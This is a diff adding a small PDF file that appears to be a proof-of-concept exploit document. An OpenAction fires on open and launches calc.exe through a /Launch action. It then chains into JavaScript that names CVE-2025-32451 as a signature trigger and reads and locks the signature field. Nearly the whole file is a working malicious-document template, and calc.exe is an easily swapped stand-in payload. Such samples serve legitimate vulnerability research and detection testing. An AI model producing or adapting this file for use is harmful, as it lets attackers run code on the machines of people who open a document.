@@ -1,0 +1,36 @@
+%PDF-1.3
+%¿÷¢þ
+1 0 obj
+<< /AcroForm << /DA (0 0 0 rg /Helv 12 Tf) /DR << /Font << /Helv << /BaseFont /Helvetica /Subtype /Type1 /Type /Font >> >> >> /Fields [ 2 0 R ] /NeedAppearances true /SigFlags 3 >> /OpenAction 3 0 R /Pages 4 0 R /Type /Catalog >>
+endobj
+2 0 obj
+<< /BS << /S /S /W 1 >> /DA (0 0 0 rg /Helv 12 Tf) /F 4 /FT /Sig /MK << /BC [ 0 0 0 ] /BG [ 1 1 1 ] >> /P 5 0 R /Rect [ 100 700 300 730 ] /Subtype /Widget /T (Signature_0) /Type /Annot >>
+endobj
+3 0 obj
+<< /Next << /JS (\napp.alert\('Chain: calc launched; now CVE-2025-32451 signature trigger'\);\nvar si = this.getField\('Signature_0'\).signatureInfo\(\);\nthis.getField\('Signature_0'\).setLock\(true\);\nJSON.stringify\(si\);\n) /S /JavaScript >> /S /Launch /Win << /D (C:\\\\Windows\\\\System32) /F (C:\\\\Windows\\\\System32\\\\calc.exe) /O (open) >> >>
+endobj
+4 0 obj
+<< /Count 1 /Kids [ 5 0 R ] /Type /Pages >>
+endobj
+5 0 obj
+<< /Annots [ 2 0 R ] /Contents 6 0 R /MediaBox [ 0 0 612 792 ] /Parent 4 0 R /Resources << >> /Type /Page >>
+endobj
+6 0 obj
+<< /Length 0 /Filter /FlateDecode >>
+stream
+
+endstream
+endobj
+xref
+0 7
+0000000000 65535 f 
+0000000015 00000 n 
+0000000260 00000 n 
+0000000463 00000 n 
+0000000834 00000 n 
+0000000893 00000 n 
+0000001017 00000 n 
+trailer << /Root 1 0 R /Size 7 /ID [<cbf0a9a604c2af4017759e8dfa1ec8bc><cbf0a9a604c2af4017759e8dfa1ec8bc>] >>
+startxref
+1087
+%%EOF
